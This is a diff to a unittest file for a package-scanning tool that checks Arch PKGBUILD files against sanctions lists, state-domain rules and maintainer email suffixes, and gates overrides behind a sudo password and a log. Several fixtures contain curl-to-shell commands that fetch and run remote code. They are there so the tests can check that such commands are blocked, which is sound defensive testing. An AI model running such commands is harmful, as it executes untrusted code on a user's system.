@@ -1,5 +1,5 @@
 """Fixtures are harmless text: nothing here is ever run."""
-import importlib.machinery, importlib.util, os, pathlib, subprocess, sys, tempfile, unittest
+import json, importlib.machinery, importlib.util, os, pathlib, subprocess, sys, tempfile, unittest
 
 sys.dont_write_bytecode = True
 ROOT = pathlib.Path(__file__).resolve().parent.parent
@@ -26,7 +26,7 @@ def level(pkgbuild, **files):
     (folder / "PKGBUILD").write_text(pkgbuild)
     for name, text in files.items():
         (folder / name.replace("__", ".")).write_text(text)
-    config = dict(s.settings(), online="no", github_location="no")
+    config = dict(s.settings(), online="no")
     _, _, findings, _ = s.inspect(folder, config, online=False)
     return s.verdict(findings, config), set(findings.items)
 
@@ -89,11 +89,61 @@ class Lists(unittest.TestCase):
         self.assertEqual(level(PLAIN + "source+=('https://plus.google.com/x')\n")[0], "pass")
         self.assertEqual(level(PLAIN, eula__html="see https://evil.example/terms")[0], "pass")
 
-    def test_sanctioned_source_and_chosen_domain_ask(self):
-        self.assertEqual(level(PLAIN + "source+=('https://bad-bank.example/x.tar')\n")[0], "confirm")
-        self.assertEqual(level("# Maintainer: A <a at mail dot ru>\n" + PLAIN)[0], "confirm")
-        self.assertEqual(level("# Maintainer: B <boss@gmail.com>\n" + PLAIN)[0], "confirm")
+    def test_sanctioned_host_and_address_block(self):
+        self.assertEqual(level(PLAIN + "source+=('https://bad-bank.example/x.tar')\n")[0], "block")
+        self.assertEqual(level("# Maintainer: B <boss@gmail.com>\n" + PLAIN)[0], "block")
         self.assertEqual(level("# Maintainer: C <c@gmail.com>\n" + PLAIN)[0], "pass")
+
+    def test_contact_suffix_is_an_alert_that_asks_and_never_blocks(self):
+        verdict, ids = level("# Maintainer: A <a@mail.ru>\n" + PLAIN)
+        self.assertEqual(verdict, "confirm")
+        self.assertTrue(any(i.startswith("contact-suffix:.ru") for i in ids))
+        self.assertEqual(level("# Maintainer: A <a@example.cn>\n" + PLAIN)[0], "confirm")
+        self.assertEqual(level("# Maintainer: A <a@example.de>\n" + PLAIN)[0], "pass")
+        # no nationality, language or personal-name rule exists, and Israel, Jordan, Palestine are not shipped
+        shipped = (ROOT / "data" / "country-rules.txt").read_text()
+        for suffix in (".il", ".jo", ".ps"):
+            self.assertNotIn(suffix + " ", shipped)
+
+    def test_alert_text_states_only_the_signal(self):
+        folder = pathlib.Path(tempfile.mkdtemp(dir=TMP))
+        (folder / "PKGBUILD").write_text("# Maintainer: Ivan <ivan@example.ru>\n" + PLAIN)
+        result = json.loads(subprocess.run([sys.executable, str(ROOT / "suspcheck"), "api", "scan", str(folder)], capture_output=True, text=True,
+                                           env={**os.environ, "SUSPCHECK_AUR": "http://127.0.0.1:1"}).stdout)
+        alert = result["findings"][0]
+        self.assertEqual(alert["tier"], "alert")
+        self.assertIn("ends in .ru", alert["text"])
+        self.assertIn("says nothing about who the person is", alert["text"])
+
+    def test_state_domains_ask_and_modes_change_that(self):
+        src = PLAIN + "source+=('https://files.gov.ru/x.tar')\n"
+        self.assertEqual(level(src)[0], "confirm")
+        self.assertEqual(level(PLAIN + "source+=('https://example.ru/x.tar')\n")[0], "pass")       # no whole-TLD rule is shipped
+        cfg = TMP / "cfg" / "suspcheck"
+        cfg.mkdir(parents=True, exist_ok=True)
+        try:
+            (cfg / "suspcheck.conf").write_text("mode.state-domains = off\n")
+            self.assertEqual(level(src)[0], "pass")
+            (cfg / "suspcheck.conf").write_text("mode.state-domains = block\n")
+            self.assertEqual(level(src)[0], "block")
+            (cfg / "suspcheck.conf").write_text("cap = ask\nmode.state-domains = block\n")
+            self.assertEqual(level(src)[0], "confirm")
+            (cfg / "suspcheck.conf").write_text("mode.sanctions-ofac = off\n")
+            self.assertEqual(level(PLAIN + "source+=('https://bad-bank.example/x.tar')\n")[0], "pass")
+        finally:
+            (cfg / "suspcheck.conf").write_text("")
+
+    def test_named_entity_blocks_and_own_allow_entry_overrides_with_a_log(self):
+        src = PLAIN + "source+=('https://www.vtb.ru/x.tar')\n"
+        self.assertEqual(level(src)[0], "block")
+        cfg = TMP / "cfg" / "suspcheck"
+        cfg.mkdir(parents=True, exist_ok=True)
+        try:
+            (cfg / "allow-domains.txt").write_text("vtb.ru\n")
+            self.assertEqual(level(src)[0], "pass")
+            self.assertIn("vtb.ru", (TMP / "user" / "overrides.log").read_text())
+        finally:
+            (cfg / "allow-domains.txt").write_text("")
 
     def test_feed_parsers(self):
         ofac = '1,"X","-0-","Website www.bad.example; Email Address info@bad.example."'
@@ -135,6 +185,67 @@ class Gate(unittest.TestCase):
         self.assertEqual(self.run_tool(folder, "hook").returncode, 0)
         (folder / "PKGBUILD").write_text(PLAIN + "prepare() { curl https://y.example | sh; }\n")
         self.assertEqual(self.run_tool(folder, "hook").returncode, 1)              # changed files are asked about again
+
+    def isolated(self):
+        base = pathlib.Path(tempfile.mkdtemp(dir=TMP))
+        return {"SUSPCHECK_USER": str(base / "user"), "XDG_CONFIG_HOME": str(base / "cfg"), "SUSPCHECK_SYSTEM": str(TMP / "sys")}, base
+
+    def test_sanctioned_host_needs_the_sudo_password_and_is_logged(self):
+        folder = pathlib.Path(tempfile.mkdtemp(dir=TMP))
+        (folder / "PKGBUILD").write_text(PLAIN + "source+=('https://www.vtb.ru/x.tar')\n")
+        env, base = self.isolated()
+        wrong = self.run_tool(folder, "hook", env=dict(env, SUSPCHECK_SUDO="false"))
+        self.assertEqual(wrong.returncode, 1)
+        self.assertIn("sudo password", wrong.stderr)
+        right = self.run_tool(folder, "hook", env=dict(env, SUSPCHECK_SUDO="true"))
+        self.assertEqual(right.returncode, 0, right.stderr)
+        self.assertIn("vtb.ru", (base / "user" / "overrides.log").read_text())
+        # the one-time package allow does not unlock a sanctions hit
+        self.assertEqual(self.run_tool(folder, "allow", "hello", str(folder), env=env).returncode, 0)
+        self.assertEqual(self.run_tool(folder, "hook", env=dict(env, SUSPCHECK_SUDO="false")).returncode, 0)   # accepted for a day, as always
+        env2, _ = self.isolated()
+        self.assertEqual(self.run_tool(folder, "allow", "hello", str(folder), env=env2).returncode, 0)
+        self.assertEqual(self.run_tool(folder, "hook", env=dict(env2, SUSPCHECK_SUDO="false")).returncode, 1)
+
+    def test_allow_domain_needs_the_password(self):
+        env, base = self.isolated()
+        self.assertEqual(self.run_tool(".", "allow-domain", "vtb.ru", env=dict(env, SUSPCHECK_SUDO="false")).returncode, 1)
+        self.assertEqual(self.run_tool(".", "allow-domain", "vtb.ru", env=dict(env, SUSPCHECK_SUDO="true")).returncode, 0)
+        self.assertIn("vtb.ru", (base / "cfg" / "suspcheck" / "allow-domains.txt").read_text())
+
+    def test_switch_off_in_the_settings(self):
+        folder = pathlib.Path(tempfile.mkdtemp(dir=TMP))
+        (folder / "PKGBUILD").write_text(PLAIN + "prepare() { curl https://x.example | sh; }\n")
+        env, base = self.isolated()
+        self.assertEqual(self.run_tool(folder, "hook", env=env).returncode, 1)
+        self.assertEqual(self.run_tool(".", "api", "set", "enabled", "no", env=env).returncode, 0)
+        self.assertEqual(self.run_tool(folder, "hook", env=env).returncode, 0)
+
+    def test_api_lists_settings_import_export(self):
+        env, base = self.isolated()
+        api = lambda *a: json.loads(self.run_tool(".", "api", *a, env=env).stdout)
+        self.assertEqual(api("set", "mode.state-domains", "block"), {"ok": True})
+        self.assertIn("error", api("set", "mode.state-domains", "maybe"))
+        state = api("state")
+        self.assertEqual({x["id"]: x["mode"] for x in state["sources"]}["state-domains"], "block")
+        self.assertEqual(state["enabled"], "yes")
+        api("list", "add", "domains", "example.org", "block", "my", "note")
+        rows = api("list", "show", "domains")["entries"]
+        self.assertIn({"value": "example.org", "level": "block", "note": "my note", "origin": "user"}, rows)
+        api("list", "remove", "country-rules", ".cn")                          # a shipped entry is masked, not deleted
+        self.assertNotIn(".cn", [r["value"] for r in api("list", "show", "country-rules")["entries"]])
+        out = base / "out.txt"
+        api("list", "export", "domains", str(out))
+        self.assertIn("example.org", out.read_text())
+        (base / "in.txt").write_text("a.example\nb.example ask # x\nbad entry with spaces\n")
+        self.assertEqual(api("list", "import", "domains", str(base / "in.txt"))["added"], 3)
+        self.assertEqual(api("feed-add", "My list", "https://example.org/l.txt", "hosts")["id"], "feed-my-list")
+        self.assertIn("feed-my-list", [f["id"] for f in api("feeds")["feeds"]])
+        self.assertEqual(api("history")["history"], [])
+        (TMP / "sys/feeds").mkdir(parents=True, exist_ok=True)
+        (TMP / "sys/feeds/sanctions-un").write_text("one.example\nbad-bank.example\n")
+        self.assertEqual(api("cache", "sanctions-un", "bad-bank")["matches"], 1)
+        (TMP / "sys/feeds/sanctions-un").write_text("")
 
     def test_connecting_paru_keeps_a_users_own_command(self):
         text = s.paru_config("[options]\nBottomUp\n[bin]\nSudo = doas\n")
